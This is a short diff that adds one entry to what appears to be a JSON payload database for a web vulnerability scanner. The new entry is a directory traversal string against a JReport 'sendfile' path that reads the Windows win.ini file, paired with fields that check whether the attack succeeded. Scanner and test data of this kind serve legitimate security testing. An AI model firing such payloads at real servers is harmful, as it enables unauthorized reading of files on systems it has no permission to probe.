@@ -29962,5 +29962,16 @@
       "expected_status_code": 200,
       "success_regex": "version|vulnerable"
     }
+  },
+  {
+    "payload_id": "OWP-474907",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Windows",
+    "injection_point": "path_parameter",
+    "payload_string": "/jreport/sendfile/help/../../../../../../../../../../../../../../Windows/win.ini",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
   }
 ]
